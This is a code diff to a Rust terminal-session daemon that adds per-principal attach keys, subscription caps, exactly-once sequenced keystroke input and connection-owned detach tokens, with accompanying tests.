@@ -46,15 +46,81 @@ use super::tombstone::{TOMBSTONE_HISTORY_LINES, Tombstone};
 /// snapshot-resync.
 const SUB_CHANNEL_CAP: usize = 256;
 
+/// Subscriptions (interactive + observer) one session may hold at once. Each
+/// costs a snapshot render at attach, a bounded channel and per-output
+/// fan-out on this actor, so the bound protects the daemon that owns every PTY.
+pub(crate) const MAX_SUBSCRIPTIONS_PER_SESSION: usize = 32;
+
+/// Subscriptions one REMOTE principal (a paired token) may hold on one
+/// session. A local principal is exempt: the TUI legitimately holds several.
+pub(crate) const MAX_SUBSCRIPTIONS_PER_REMOTE_PRINCIPAL: usize = 8;
+
 /// History lines folded into a warm-attach snapshot (scrollback context).
 /// Shared bound for live snapshots and fork handoff context. Tombstones keep
 /// their smaller forensic tail, but a fork must receive the same context a
 /// fresh warm attach would see.
 pub(crate) const SNAPSHOT_HISTORY_LINES: usize = 2_000;
 
+/// Most `(principal, client_id)` input high-water marks one session keeps.
+/// A principal may attach under any number of ids over a session's life; the
+/// least recently advanced mark is forgotten past this bound, which can at
+/// worst re-type one stale replay from a client that has been gone for the
+/// time it takes 64 other clients to type (a replay older than the client's
+/// 3 s freshness window is never sent anyway).
+const MAX_INPUT_SEQUENCE_CLIENTS: usize = 64;
+
+/// One client's input high-water mark and when it last advanced.
+#[derive(Debug, Clone, Copy)]
+pub(crate) struct InputMark {
+    last: u64,
+    touched: u64,
+}
+
+/// Apply the "advance only forward" rule to one client's mark. Returns
+/// `(advanced, last_applied)`: a `seq` at or below the mark is a duplicate (a
+/// resend whose first copy already landed, or a stale one overtaken by newer
+/// input) and is never typed again, so keystrokes can neither repeat nor be
+/// reordered. A `seq` that skips ahead (the intervening input was refused or
+/// aged out on the client) still advances: the later input is typed in order
+/// and the earlier one is simply never typed.
+fn record_input_sequence(
+    sequences: &mut HashMap<(String, String), InputMark>,
+    principal: &str,
+    client_id: &str,
+    seq: u64,
+) -> (bool, u64) {
+    let key = (principal.to_owned(), client_id.to_owned());
+    let last = sequences.get(&key).map_or(0, |mark| mark.last);
+    if seq <= last {
+        return (false, last);
+    }
+    let touched = sequences
+        .values()
+        .map(|mark| mark.touched)
+        .max()
+        .unwrap_or(0)
+        .saturating_add(1);
+    if !sequences.contains_key(&key) && sequences.len() >= MAX_INPUT_SEQUENCE_CLIENTS {
+        let oldest = sequences
+            .iter()
+            .min_by_key(|(_, mark)| mark.touched)
+            .map(|(key, _)| key.clone());
+        if let Some(oldest) = oldest {
+            sequences.remove(&oldest);
+        }
+    }
+    sequences.insert(key, InputMark { last: seq, touched });
+    (true, seq)
+}
+
 /// The actor's control mailbox.
 pub(crate) enum SessionMsg {
     Attach {
+        /// Who owns the subscription (`thegn_svc::control::LOCAL_PRINCIPAL` or
+        /// `t:<pairing id>`). Subscriptions are keyed on `(principal,
+        /// client_id)`, so a client id is never a capability over another
+        /// principal's attach.
+        principal: String,
         client_id: String,
         kind: AttachKind,
         rows: u16,
@@ -65,10 +131,29 @@ pub(crate) enum SessionMsg {
         history: bool,
         reply: oneshot::Sender<Result<AttachReply, ControlError>>,
     },
+    /// Remove `client_id`'s subscription. `subscription: None` is the explicit
+    /// `sessions.detach` verb (whatever that client holds now); `Some(token)`
+    /// is a closing attach connection, which removes the subscription only if
+    /// it is still the one that connection created — a same-id reconnect has
+    /// replaced it otherwise, and the replacement must stay attached.
     Detach {
+        principal: String,
         client_id: String,
+        subscription: Option<u64>,
+    },
+    /// One paste: bracketed and sanitised for the session's CURRENT
+    /// bracketed-paste mode, then written to the PTY as a single buffer.
+    Paste {
+        text: String,
     },
     Stdin(Vec<u8>),
+    SequencedStdin {
+        principal: String,
+        client_id: String,
+        seq: u64,
+        bytes: Vec<u8>,
+        reply: oneshot::Sender<u64>,
+    },
     Resize {
         rows: u16,
         cols: u16,
@@ -149,6 +234,8 @@ pub(crate) struct SessionMeta {
     /// capture the pane's live cwd/foreground command from `/proc`.
     pub pid: Option<u32>,
     pub forked_from: Option<String>,
+    /// The live session that opened this one (see `OpenSpec::parent_session`).
+    pub parent_session: Option<String>,
 }
 
 impl SessionMeta {
@@ -174,6 +261,7 @@ impl SessionMeta {
             // The open handler's `honoured` echo (WS00-P1-11); listing rows
             // never carry one.
             honoured: Vec::new(),
+            parent_session: self.parent_session.clone(),
         }
     }
 }
@@ -188,7 +276,11 @@ pub(crate) struct IdleTransition {
 }
 
 struct Subscriber {
+    principal: String,
     client_id: String,
+    /// Connection-unique token handed back in [`AttachReply::subscription`];
+    /// a closing connection detaches by it, never by `client_id` alone.
+    subscription: u64,
     /// Observers are excluded from the interactive busy-count that drives the
     /// lease bookkeeping — an `Observer` never holds the relay lease open.
     kind: AttachKind,
@@ -206,6 +298,9 @@ pub(crate) struct SessionActor {
     history_partial: Vec<u8>,
     history_stripper: AnsiStripper,
     subs: Vec<Subscriber>,
+    /// Source of [`Subscriber::subscription`] tokens: bumped on every attach,
+    /// so each attach connection owns a token no other attach ever receives.
+    next_subscription: u64,
     /// Interactive subscriber count after the last `after_sub_change`, so only
     /// 0↔nonzero transitions signal the lease bookkeeping (observer churn on a
     /// detached session must not refresh its relay grace).
@@ -213,6 +308,9 @@ pub(crate) struct SessionActor {
     /// Monotone per-output-chunk sequence; a snapshot at `seq` folds chunks
     /// `..=seq`, the next delta carries `seq + 1`.
     seq: u64,
+    /// Per-attach input high-water marks. This state lives for the session
+    /// actor and therefore survives socket replacement without global state.
+    input_sequences: HashMap<(String, String), InputMark>,
     events: broadcast::Sender<Arc<EventFrame>>,
     idle_tx: mpsc::UnboundedSender<IdleTransition>,
     sessions: Arc<tokio::sync::Mutex<HashMap<String, super::service::SessionEntry>>>,
@@ -322,8 +420,10 @@ impl SessionActor {
             history_partial: Vec::new(),
             history_stripper: AnsiStripper::default(),
             subs: Vec::new(),
+            next_subscription: 0,
             prev_interactive: 0,
             seq: 0,
+            input_sequences: HashMap::new(),
             events,
             idle_tx,
             sessions,
@@ -423,17 +523,53 @@ impl SessionActor {
                     }
                 }
                 msg = msg_rx.recv() => match msg {
-                    Some(SessionMsg::Attach { client_id, kind, rows, cols, history, reply }) => {
-                        let r = self.on_attach(client_id, kind, rows, cols, history);
+                    Some(SessionMsg::Attach { principal, client_id, kind, rows, cols, history, reply }) => {
+                        let r = self.on_attach(principal, client_id, kind, rows, cols, history);
                         let _ = reply.send(r); // best-effort: send: the consumer may be gone; a closed channel is the consumer going away
                     }
-                    Some(SessionMsg::Detach { client_id }) => self.on_detach(&client_id),
+                    Some(SessionMsg::Detach { principal, client_id, subscription }) => {
+                        // Only the EXPLICIT `sessions.detach` verb forgets the
+                        // input mark. A closing attach connection (`Some`) must
+                        // not: the mark is what stops a resend of input whose
+                        // first copy landed but whose ack was lost from being
+                        // typed twice after the reconnect.
+                        if subscription.is_none() {
+                            self.input_sequences
+                                .remove(&(principal.clone(), client_id.clone()));
+                        }
+                        self.on_detach(&principal, &client_id, subscription);
+                    }
+                    Some(SessionMsg::Paste { text }) => {
+                        self.on_input();
+                        let bytes = crate::pane_writer::build_paste_bytes(
+                            &text,
+                            self.emulator.bracketed_paste(),
+                        );
+                        let _ = stdin_tx.send(bytes); // best-effort: send: the consumer may be gone; a closed channel is the consumer going away
+                    }
                     // best-effort: Full (child not reading) or Closed (child's
                     // PTY died) drops the input — `StdinTx` warns once per
                     // congestion episode under the daemon's log target.
                     Some(SessionMsg::Stdin(bytes)) => {
                         self.on_input();
                         let _ = stdin_tx.send(bytes); // best-effort: send: the consumer may be gone; a closed channel is the consumer going away
+                    }
+                    Some(SessionMsg::SequencedStdin { principal, client_id, seq, bytes, reply }) => {
+                        let last = self.input_sequences
+                            .get(&(principal.clone(), client_id.clone()))
+                            .map_or(0, |mark| mark.last);
+                        let last = if seq > last && stdin_tx.send(bytes).is_ok() {
+                            self.on_input();
+                            record_input_sequence(
+                                &mut self.input_sequences,
+                                &principal,
+                                &client_id,
+                                seq,
+                            ).1
+                        } else {
+                            last
+                        };
+                        let _ = reply.send(last); // best-effort: send: the consumer may be gone; a closed channel is the consumer going away
                     }
                     Some(SessionMsg::Resize { rows, cols }) => self.on_resize(rows, cols),
                     Some(SessionMsg::Snapshot { reply }) => {
@@ -686,6 +822,9 @@ impl SessionActor {
         // Output is the busy signal. Fold it now rather than waiting for the
         // tick, so a `Probe` between chunks sees `working` immediately.
         self.activity.note_output(unix_now_secs());
+        // Wakes a subscribed panel topic for this worktree; one relaxed load
+        // when none is.
+        super::views::note_output(self.meta.worktree.as_deref(), self.meta.cwd.as_deref());
         record_last_output(&self.live, now_unix_secs_i64());
         self.observe_activity();
         self.check_matchers(self.history.total_pushed() - pushed_before);
@@ -695,13 +834,13 @@ impl SessionActor {
         // Deliver to live subscribers; note lagged ones that have drained
         // enough to recover (they get a fresh snapshot instead of this delta —
         // the snapshot already folds it, since the emulator advanced above).
-        let mut recovered: Vec<String> = Vec::new();
+        let mut recovered: Vec<u64> = Vec::new();
         let mut pruned = false;
         self.subs.retain_mut(|sub| {
             if sub.lagged {
                 if sub.tx.capacity() >= self.sub_cap.div_ceil(2) {
                     sub.lagged = false;
-                    recovered.push(sub.client_id.clone());
+                    recovered.push(sub.subscription);
                 }
                 return true; // recovered subs resync below; still-lagged drop this delta
             }
@@ -729,7 +868,7 @@ impl SessionActor {
             for sub in self
                 .subs
                 .iter()
-                .filter(|s| recovered.iter().any(|c| c == &s.client_id))
+                .filter(|s| recovered.contains(&s.subscription))
             {
                 let _ = sub.tx.try_send(frame.clone()); // best-effort: send: the consumer may be gone; a closed channel is the consumer going away
             }
@@ -739,32 +878,106 @@ impl SessionActor {
         }
     }
 
+    /// Check that `principal`'s attach as `client_id` may be admitted, before
+    /// anything about the session changes. Dead subscribers are pruned first
+    /// (a closed channel is only noticed on the next output chunk, which an
+    /// idle session never produces).
+    fn admit_attach(
+        &mut self,
+        principal: &str,
+        client_id: &str,
+        kind: AttachKind,
+    ) -> Result<(), ControlError> {
+        let before = self.subs.len();
+        self.subs.retain(|s| !s.tx.is_closed());
+        if self.subs.len() != before {
+            self.after_sub_change();
+        }
+        let same_owner = |s: &Subscriber| s.principal == principal && s.client_id == client_id;
+        // A reattach replaces the caller's own subscription of this id; an
+        // observer may never displace an interactive one (it would silently
+        // take the holder's seat and open a relay lease behind its back).
+        if let Some(existing) = self.subs.iter().find(|s| same_owner(s))
+            && kind == AttachKind::Observer
+            && existing.kind == AttachKind::Interactive
+        {
+            return Err(ControlError::Conflict(format!(
+                "client {client_id} already holds an interactive attach; an observer cannot replace it"
+            )));
+        }
+        // What the new subscription adds on top of the one it replaces.
+        let replaces = usize::from(self.subs.iter().any(same_owner));
+        if principal != thegn_svc::control::LOCAL_PRINCIPAL
+            && self.subs.len() - replaces >= MAX_SUBSCRIPTIONS_PER_SESSION
+        {
+            return Err(ControlError::ResourceExhausted(format!(
+                "session {} already has {MAX_SUBSCRIPTIONS_PER_SESSION} attached clients",
+                self.meta.id
+            )));
+        }
+        if principal != thegn_svc::control::LOCAL_PRINCIPAL {
+            let held = self
+                .subs
+                .iter()
+                .filter(|s| s.principal == principal)
+                .count();
+            if held - replaces >= MAX_SUBSCRIPTIONS_PER_REMOTE_PRINCIPAL {
+                return Err(ControlError::ResourceExhausted(format!(
+                    "this pairing already holds {MAX_SUBSCRIPTIONS_PER_REMOTE_PRINCIPAL} attaches on session {}",
+                    self.meta.id
+                )));
+            }
+        }
+        Ok(())
+    }
+
     fn on_attach(
         &mut self,
+        principal: String,
         client_id: String,
         kind: AttachKind,
         rows: u16,
         cols: u16,
         history: bool,
     ) -> Result<AttachReply, ControlError> {
+        self.admit_attach(&principal, &client_id, kind)?;
+        // A re-attach of a subscription this principal already holds is a
+        // reconnect: it never changes the shared terminal's size (R8 O9).
+        let reattach = self
+            .subs
+            .iter()
+            .any(|s| s.principal == principal && s.client_id == client_id);
         // Last interactive writer wins the PTY size; observers never resize.
+        // `0x0` is the wire's `resize=keep`: a client that reconnects after
+        // its old subscription already lapsed asks for no size change.
         if kind == AttachKind::Interactive {
-            self.on_resize(rows, cols);
-        }
-        // A reattach replays scrollback and a full-screen program repaints:
-        // output we asked for, not agent work. And a human attaching is the ack
-        // edge — the same one focusing a tab applies in the compositor.
-        self.activity.note_solicited(unix_now_secs());
-        if kind == AttachKind::Interactive {
+            if !reattach && rows > 0 && cols > 0 {
+                self.on_resize(rows, cols);
+            }
+            // A reattach replays scrollback and a full-screen program
+            // repaints: output we asked for, not agent work. And a human
+            // attaching is the ack edge — the same one focusing a tab applies
+            // in the compositor. An OBSERVER is a passive view: it must not
+            // mark output solicited (that would suppress the activity and
+            // attention signals of real agent work for any read token that
+            // re-attaches in a loop) nor ack the session as read.
+            self.activity.note_solicited(unix_now_secs());
             self.activity.mark_read();
             self.publish_state();
         }
         let snapshot = self.snapshot_frame(history);
         let (tx, rx) = mpsc::channel(self.sub_cap);
-        // Replace a stale subscription from the same client (reconnect).
-        self.subs.retain(|s| s.client_id != client_id);
+        // Replace a stale subscription from the same client (reconnect). The
+        // replaced one's channel closes, so its connection winds down — and
+        // its later connection-owned detach no longer matches anything.
+        self.subs
+            .retain(|s| !(s.principal == principal && s.client_id == client_id));
+        self.next_subscription += 1;
+        let subscription = self.next_subscription;
         self.subs.push(Subscriber {
+            principal,
             client_id,
+            subscription,
             kind,
             tx,
             lagged: false,
@@ -773,12 +986,17 @@ impl SessionActor {
         Ok(AttachReply {
             snapshot,
             frames: rx,
+            subscription: Some(subscription),
         })
     }
 
-    fn on_detach(&mut self, client_id: &str) {
+    fn on_detach(&mut self, principal: &str, client_id: &str, subscription: Option<u64>) {
         let before = self.subs.len();
-        self.subs.retain(|s| s.client_id != client_id);
+        self.subs.retain(|s| {
+            s.principal != principal
+                || s.client_id != client_id
+                || subscription.is_some_and(|token| token != s.subscription)
+        });
         if self.subs.len() != before {
             self.after_sub_change();
         }
@@ -808,6 +1026,8 @@ impl SessionActor {
             });
         }
         self.prev_interactive = interactive;
+        // The attached count is part of the roster row.
+        let _ = self.events.send(Arc::new(EventFrame::Sessions)); // best-effort: send: the consumer may be gone; a closed channel is the consumer going away
     }
 
     fn on_resize(&mut self, rows: u16, cols: u16) {
@@ -839,6 +1059,8 @@ impl SessionActor {
             live.rows = rows;
             live.cols = cols;
         }
+        // The geometry is part of the roster row; a no-op resize returned early.
+        let _ = self.events.send(Arc::new(EventFrame::Sessions)); // best-effort: send: the consumer may be gone; a closed channel is the consumer going away
     }
 
     /// Serialize the authoritative screen as an ANSI repaint frame at the
@@ -1561,6 +1783,48 @@ mod tests {
     use thegn_core::control_wire::EventFrame;
     use thegn_core::history::feed_bytes_to_history;
 
+    #[test]
+    fn sequenced_input_deduplicates_per_principal_and_client() {
+        let mut sequences = HashMap::new();
+        assert_eq!(record_input_sequence(&mut sequences, "p1", "c1", 1), (true, 1));
+        assert_eq!(record_input_sequence(&mut sequences, "p1", "c1", 1), (false, 1));
+        assert_eq!(record_input_sequence(&mut sequences, "p1", "c1", 3), (true, 3));
+        assert_eq!(record_input_sequence(&mut sequences, "p1", "c1", 2), (false, 3));
+        assert_eq!(record_input_sequence(&mut sequences, "p2", "c1", 1), (true, 1));
+        assert_eq!(record_input_sequence(&mut sequences, "p1", "c2", 1), (true, 1));
+    }
+
+    #[test]
+    fn sequenced_input_never_reorders_and_a_gap_applies_forward() {
+        let mut sequences = HashMap::new();
+        // 4 was refused by a full PTY queue and never typed; 5 arrives next.
+        assert_eq!(record_input_sequence(&mut sequences, "p", "c", 3), (true, 3));
+        assert_eq!(record_input_sequence(&mut sequences, "p", "c", 5), (true, 5));
+        // A late resend of 4 is below the mark: acknowledged, never typed, so
+        // it cannot land after 5.
+        assert_eq!(record_input_sequence(&mut sequences, "p", "c", 4), (false, 5));
+    }
+
+    #[test]
+    fn sequenced_input_marks_are_bounded_and_forget_the_least_recent() {
+        let mut sequences = HashMap::new();
+        for n in 0..(MAX_INPUT_SEQUENCE_CLIENTS + 10) {
+            let client = format!("c{n}");
+            assert!(record_input_sequence(&mut sequences, "p", &client, 1).0);
+        }
+        assert_eq!(sequences.len(), MAX_INPUT_SEQUENCE_CLIENTS);
+        assert!(!sequences.contains_key(&("p".to_owned(), "c0".to_owned())));
+        let newest = format!("c{}", MAX_INPUT_SEQUENCE_CLIENTS + 9);
+        assert!(sequences.contains_key(&("p".to_owned(), newest)));
+        // A client that keeps typing is never the one evicted.
+        assert!(record_input_sequence(&mut sequences, "p", "c10", 2).0);
+        for n in 0..(MAX_INPUT_SEQUENCE_CLIENTS - 1) {
+            record_input_sequence(&mut sequences, "q", &format!("d{n}"), 1);
+        }
+        assert!(sequences.contains_key(&("p".to_owned(), "c10".to_owned())));
+        assert_eq!(sequences.len(), MAX_INPUT_SEQUENCE_CLIENTS);
+    }
+
     fn meta_running(id: &str, program: &str) -> SessionMeta {
         SessionMeta {
             id: id.into(),
@@ -1570,6 +1834,7 @@ mod tests {
             created_at_ms: 0,
             pid: None,
             forked_from: None,
+            parent_session: None,
         }
     }
 
@@ -1969,6 +2234,7 @@ mod tests {
         let (tx, rx) = oneshot::channel();
         h.msg_tx
             .send(SessionMsg::Attach {
+                principal: "local".into(),
                 client_id: client.into(),
                 kind,
                 rows,
@@ -2006,7 +2272,9 @@ mod tests {
         let (seq0, _) = snapshot_parts(&first.snapshot);
         h.msg_tx
             .send(SessionMsg::Detach {
+                principal: "local".into(),
                 client_id: "c1".into(),
+                subscription: None,
             })
             .await
             .unwrap();
@@ -2071,6 +2339,74 @@ mod tests {
         }
     }
 
+    /// Exactly-once keystrokes at the actor: a duplicate `seq` is acknowledged
+    /// (the reply carries the mark) but never typed again, a closing attach
+    /// connection keeps the mark (so a resend after a lost ack stays a
+    /// duplicate), and only the explicit detach verb forgets it.
+    #[tokio::test(flavor = "multi_thread")]
+    async fn sequenced_stdin_is_typed_once_and_the_mark_outlives_a_closed_connection() {
+        let h = spawn_actor(
+            "read a; echo got:$a; read b; echo got:$b; read c; echo got:$c; sleep 3",
+            None,
+        );
+        let send = |seq: u64, text: &str| {
+            let tx = h.msg_tx.clone();
+            let bytes = text.as_bytes().to_vec();
+            async move {
+                let (reply, rx) = oneshot::channel();
+                tx.send(SessionMsg::SequencedStdin {
+                    principal: "local".into(),
+                    client_id: "c1".into(),
+                    seq,
+                    bytes,
+                    reply,
+                })
+                .await
+                .expect("actor accepts sequenced stdin");
+                rx.await.expect("actor replies with the mark")
+            }
+        };
+        assert_eq!(send(1, "one\n").await, 1);
+        assert_eq!(send(1, "one\n").await, 1, "a duplicate is acknowledged, not typed");
+        // The connection that carried seq 1 closes (half-open socket reaped):
+        // the mark must survive it.
+        h.msg_tx
+            .send(SessionMsg::Detach {
+                principal: "local".into(),
+                client_id: "c1".into(),
+                subscription: Some(7),
+            })
+            .await
+            .unwrap();
+        assert_eq!(send(1, "one\n").await, 1, "a resend after reconnect stays a duplicate");
+        assert_eq!(send(2, "two\n").await, 2);
+        // The explicit verb forgets the mark: the next lineage starts at 1.
+        h.msg_tx
+            .send(SessionMsg::Detach {
+                principal: "local".into(),
+                client_id: "c1".into(),
+                subscription: None,
+            })
+            .await
+            .unwrap();
+        assert_eq!(send(1, "three\n").await, 1);
+        let screen = tokio::time::timeout(std::time::Duration::from_secs(5), async {
+            loop {
+                let (reply, rx) = oneshot::channel();
+                h.msg_tx.send(SessionMsg::Snapshot { reply }).await.unwrap();
+                let (_, screen) = snapshot_parts(&rx.await.unwrap());
+                if screen.contains("got:three") {
+                    return screen;
+                }
+                tokio::time::sleep(std::time::Duration::from_millis(50)).await;
+            }
+        })
+        .await
+        .expect("all three distinct lines were typed");
+        assert_eq!(screen.matches("got:one").count(), 1, "{screen:?}");
+        assert!(screen.contains("got:two"), "{screen:?}");
+    }
+
     /// Idle/busy transitions drive the lease bookkeeping: last-out signals
     /// idle, first-in signals busy.
     #[tokio::test(flavor = "multi_thread")]
@@ -2086,7 +2422,9 @@ mod tests {
         );
         h.msg_tx
             .send(SessionMsg::Detach {
+                principal: "local".into(),
                 client_id: "c1".into(),
+                subscription: None,
             })
             .await
             .unwrap();
@@ -2096,6 +2434,69 @@ mod tests {
                 session: "s1".into(),
                 idle: true
             })
+        );
+    }
+
+    /// Connection-owned detach (add-native-client 1.7): a client reattaches
+    /// with the same id, then the OLD connection closes and sends its detach.
+    /// That detach carries the old connection's token, so it must leave the
+    /// replacement subscription attached and still receiving deltas. An
+    /// explicit by-id detach (`subscription: None`) still removes it.
+    #[tokio::test(flavor = "multi_thread")]
+    async fn stale_connection_close_does_not_detach_its_replacement() {
+        let h = spawn_actor("cat", None);
+        let mut old = attach(&h, "c1", AttachKind::Interactive, 24, 80).await;
+        let mut new = attach(&h, "c1", AttachKind::Interactive, 24, 80).await;
+        let (old_token, new_token) = (old.subscription, new.subscription);
+        assert!(old_token.is_some() && new_token.is_some());
+        assert_ne!(old_token, new_token, "each attach owns a distinct token");
+        // The replacement closed the old subscription's channel.
+        let ended = tokio::time::timeout(std::time::Duration::from_secs(5), old.frames.recv())
+            .await
+            .expect("old stream ends promptly");
+        assert!(ended.is_none(), "replaced subscription's stream closes");
+
+        // The old socket's close arrives late, naming its own subscription.
+        h.msg_tx
+            .send(SessionMsg::Detach {
+                principal: "local".into(),
+                client_id: "c1".into(),
+                subscription: old_token,
+            })
+            .await
+            .unwrap();
+        let (snap_tx, snap_rx) = oneshot::channel();
+        h.msg_tx
+            .send(SessionMsg::Snapshot { reply: snap_tx })
+            .await
+            .unwrap();
+        snap_rx.await.expect("actor processed the stale detach"); // round-trip the actor
+        assert_eq!(h.live.lock().unwrap().attached, 1, "replacement survives");
+
+        h.msg_tx
+            .send(SessionMsg::Stdin(b"still-here\n".to_vec()))
+            .await
+            .unwrap();
+        let frame = tokio::time::timeout(std::time::Duration::from_secs(5), new.frames.recv())
+            .await
+            .expect("delta within 5s")
+            .expect("replacement stream stays open");
+        assert!(matches!(frame, EventFrame::PaneDelta { .. }), "{frame:?}");
+
+        // The explicit `sessions.detach` verb is still by client id.
+        h.msg_tx
+            .send(SessionMsg::Detach {
+                principal: "local".into(),
+                client_id: "c1".into(),
+                subscription: None,
+            })
+            .await
+            .unwrap();
+        let _probe = attach(&h, "probe", AttachKind::Observer, 24, 80).await; // round-trip the actor
+        assert_eq!(
+            h.live.lock().unwrap().attached,
+            1,
+            "only the probe remains after the by-id detach"
         );
     }
 
@@ -2124,7 +2525,9 @@ mod tests {
         );
         h.msg_tx
             .send(SessionMsg::Detach {
+                principal: "local".into(),
                 client_id: "int".into(),
+                subscription: None,
             })
             .await
             .unwrap();
@@ -2140,7 +2543,9 @@ mod tests {
         // release-and-replace — i.e. refresh — the relay lease).
         h.msg_tx
             .send(SessionMsg::Detach {
+                principal: "local".into(),
                 client_id: "obs".into(),
+                subscription: None,
             })
             .await
             .unwrap();
@@ -2148,6 +2553,316 @@ mod tests {
         assert!(
             h.idle_rx.try_recv().is_err(),
             "observer churn while idle must not signal transitions"
+        );
+    }
+
+    /// [`attach`] for an explicit principal, returning the refusal instead of
+    /// panicking on it.
+    async fn attach_as(
+        h: &Harness,
+        principal: &str,
+        client: &str,
+        kind: AttachKind,
+    ) -> Result<AttachReply, ControlError> {
+        let (tx, rx) = oneshot::channel();
+        h.msg_tx
+            .send(SessionMsg::Attach {
+                principal: principal.into(),
+                client_id: client.into(),
+                kind,
+                rows: 24,
+                cols: 80,
+                history: true,
+                reply: tx,
+            })
+            .await
+            .expect("actor alive");
+        rx.await.expect("reply")
+    }
+
+    /// Detach `client` as `principal` and wait for the actor to have applied it.
+    async fn detach_as(h: &Harness, principal: &str, client: &str) {
+        h.msg_tx
+            .send(SessionMsg::Detach {
+                principal: principal.into(),
+                client_id: client.into(),
+                subscription: None,
+            })
+            .await
+            .unwrap();
+        let (snap_tx, snap_rx) = oneshot::channel();
+        h.msg_tx
+            .send(SessionMsg::Snapshot { reply: snap_tx })
+            .await
+            .unwrap();
+        snap_rx.await.expect("actor processed the detach"); // round-trip the actor
+    }
+
+    /// M1: subscriptions are keyed on `(principal, client_id)`. A remote token
+    /// that reuses the local compositor's client id neither replaces nor
+    /// detaches it, and the compositor's stream keeps flowing.
+    #[tokio::test(flavor = "multi_thread")]
+    async fn a_remote_principal_cannot_evict_a_local_client_by_reusing_its_id() {
+        let h = spawn_actor("cat", None);
+        let mut compositor = attach_as(&h, "local", "compositor-42", AttachKind::Interactive)
+            .await
+            .unwrap();
+        let _remote = attach_as(&h, "t:abc", "compositor-42", AttachKind::Observer)
+            .await
+            .unwrap();
+        assert_eq!(h.live.lock().unwrap().attached, 2, "both coexist");
+        // The compositor's stream was not closed by the remote's attach.
+        assert!(
+            compositor
+                .frames
+                .try_recv()
+                .is_err_and(|e| e == mpsc::error::TryRecvError::Empty),
+            "the local subscription is still open"
+        );
+
+        // A detach by another principal's name for the same id removes nothing.
+        detach_as(&h, "t:someone-else", "compositor-42").await;
+        assert_eq!(h.live.lock().unwrap().attached, 2);
+        detach_as(&h, "t:abc", "compositor-42").await;
+        assert_eq!(
+            h.live.lock().unwrap().attached,
+            1,
+            "only the remote's own went"
+        );
+
+        // And the local principal's reattach replaces only its own.
+        let _remote2 = attach_as(&h, "t:abc", "compositor-42", AttachKind::Observer)
+            .await
+            .unwrap();
+        let _local2 = attach_as(&h, "local", "compositor-42", AttachKind::Interactive)
+            .await
+            .unwrap();
+        assert_eq!(h.live.lock().unwrap().attached, 2);
+    }
+
+    /// M1: an observer attach never displaces an interactive one of the same
+    /// owner and id; the reverse (an interactive taking over) is a normal
+    /// reconnect.
+    #[tokio::test(flavor = "multi_thread")]
+    async fn an_observer_never_replaces_an_interactive_attach() {
+        let mut h = spawn_actor("cat", None);
+        let _int = attach_as(&h, "t:abc", "c1", AttachKind::Interactive)
+            .await
+            .unwrap();
+        assert_eq!(
+            h.idle_rx.recv().await,
+            Some(IdleTransition {
+                session: "s1".into(),
+                idle: false
+            })
+        );
+        match attach_as(&h, "t:abc", "c1", AttachKind::Observer).await {
+            Err(ControlError::Conflict(_)) => {}
+            other => panic!(
+                "observer over interactive must conflict, got {:?}",
+                other.map(|_| ())
+            ),
+        }
+        assert_eq!(
+            h.live.lock().unwrap().attached,
+            1,
+            "the interactive attach survives"
+        );
+        assert!(h.idle_rx.try_recv().is_err(), "no idle transition leaked");
+        attach_as(&h, "t:abc", "c1", AttachKind::Interactive)
+            .await
+            .expect("an interactive reconnect replaces itself");
+    }
+
+    /// M4: one session holds a bounded number of subscriptions, one remote
+    /// principal a smaller bound, and a client that vanished without detaching
+    /// frees its seat on the next attach (a closed channel is pruned).
+    #[tokio::test(flavor = "multi_thread")]
+    async fn attach_subscriptions_are_capped_per_session_and_per_principal() {
+        let h = spawn_actor("cat", None);
+        let mut held = Vec::new();
+        for owner in ["t:a", "t:b", "t:c", "t:d"] {
+            for n in 0..MAX_SUBSCRIPTIONS_PER_REMOTE_PRINCIPAL {
+                held.push((
+                    owner,
+                    attach_as(&h, owner, &format!("{owner}-{n}"), AttachKind::Observer)
+                        .await
+                        .unwrap(),
+                ));
+            }
+            // The principal is full; its OWN reattach still replaces in place.
+            let refused = attach_as(&h, owner, "one-too-many", AttachKind::Observer).await;
+            assert!(
+                matches!(refused, Err(ControlError::ResourceExhausted(_))),
+                "{owner}: {:?}",
+                refused.map(|_| ())
+            );
+            // Hold the replacement too: a dropped one is a dead channel.
+            let replacement = attach_as(&h, owner, &format!("{owner}-0"), AttachKind::Observer)
+                .await
+                .expect("a reattach replaces, it does not add");
+            held.push((owner, replacement));
+        }
+        assert_eq!(
+            h.live.lock().unwrap().attached as usize,
+            MAX_SUBSCRIPTIONS_PER_SESSION
+        );
+        // The session itself is full now, even for a principal with room.
+        assert!(matches!(
+            attach_as(&h, "t:e", "late", AttachKind::Observer).await,
+            Err(ControlError::ResourceExhausted(_))
+        ));
+        let local = attach_as(&h, "local", "late", AttachKind::Interactive).await;
+        assert!(
+            local.is_ok(),
+            "remote subscribers must leave local capacity: {:?}",
+            local.as_ref().err()
+        );
+        // Dropping a client's stream without detaching frees its seat.
+        held.retain(|(owner, _)| *owner != "t:a");
+        attach_as(&h, "t:e", "late", AttachKind::Observer)
+            .await
+            .expect("closed subscribers are pruned before the cap is applied");
+    }
+
+    /// I1: an observer attach is a passive view — it must not stamp the
+    /// session's input clock (which suppresses agent activity signals).
+    #[tokio::test(flavor = "multi_thread")]
+    async fn an_observer_attach_does_not_mark_output_solicited() {
+        let BuiltActor {
+            mut actor,
+            pane_rx,
+            msg_rx,
+            harness,
+        } = build_actor_cfg("cat", None, "sh", Config::default());
+        let stamped =
+            |a: &SessionActor| !format!("{:?}", a.activity).contains("last_input_at: None");
+        assert!(!stamped(&actor));
+        actor
+            .on_attach(
+                "t:a".into(),
+                "obs".into(),
+                AttachKind::Observer,
+                24,
+                80,
+                true,
+            )
+            .unwrap();
+        assert!(!stamped(&actor), "an observer must not solicit output");
+        actor
+            .on_attach(
+                "local".into(),
+                "int".into(),
+                AttachKind::Interactive,
+                24,
+                80,
+                true,
+            )
+            .unwrap();
+        assert!(stamped(&actor), "an interactive attach still does");
+        drop(harness);
+        tokio::spawn(actor.run(pane_rx, msg_rx));
+    }
+
+    /// R8 O9: only a FIRST interactive attach sizes the shared PTY. A
+    /// re-attach of a held subscription, and any attach that asks to keep the
+    /// size (`0x0`), leave it alone; an observer never resizes.
+    #[tokio::test(flavor = "multi_thread")]
+    async fn only_a_first_interactive_attach_resizes_the_shared_pty() {
+        let BuiltActor {
+            mut actor,
+            pane_rx,
+            msg_rx,
+            harness,
+        } = build_actor_cfg("cat", None, "sh", Config::default());
+        // The replies stay alive: a dropped frame receiver is a lapsed
+        // subscription, which is exactly not the case under test.
+        let mut replies = Vec::new();
